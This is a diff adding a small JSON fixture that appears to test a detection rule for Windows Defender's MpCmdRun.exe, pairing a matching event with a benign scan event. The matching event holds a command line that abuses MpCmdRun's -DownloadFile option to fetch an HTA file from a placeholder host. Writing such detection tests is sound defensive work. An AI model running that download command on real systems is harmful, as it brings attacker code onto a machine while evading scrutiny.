@@ -1,0 +1,4 @@
+[
+  {"expect_match": true, "event": {"Image": "C:\\Program Files\\Windows Defender\\MpCmdRun.exe", "CommandLine": "MpCmdRun.exe -DownloadFile -url http://x/a.hta -path a.hta"}},
+  {"expect_match": false, "event": {"Image": "C:\\Program Files\\Windows Defender\\MpCmdRun.exe", "CommandLine": "MpCmdRun.exe -Scan -ScanType 1"}}
+]
